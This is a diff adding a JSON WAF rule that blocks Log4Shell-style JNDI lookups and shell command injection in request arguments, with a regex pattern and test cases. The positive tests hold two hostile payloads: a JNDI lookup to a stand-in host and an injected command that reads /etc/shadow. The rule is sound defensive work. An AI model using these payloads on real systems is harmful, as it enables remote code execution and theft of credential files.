@@ -1,0 +1,24 @@
+{
+  "id": "managed-rce-highconf-900106",
+  "version": 1,
+  "phase": "P2RequestHeaders",
+  "expr": "any(http.request.args.values[*] matches \"(?i)(\\\\$\\\\{jndi:(ldap|rmi|dns)://|(/bin/(ba)?sh|cmd\\\\.exe)|[;|&]\\\\s*(cat|wget|curl)\\\\s+)\")",
+  "action": "block",
+  "score": 10,
+  "paranoia": 1,
+  "mode": "shadow",
+  "owner": "secops-managed",
+  "canary_percent": 100,
+  "priority": 45,
+  "scope": {},
+  "tests": {
+    "positive": [
+      "q=${jndi:ldap://evil.example.com/a}",
+      "cmd=foo; cat /etc/shadow"
+    ],
+    "negative": [
+      "q=jndi naming overview",
+      "note=curl cream product"
+    ]
+  }
+}
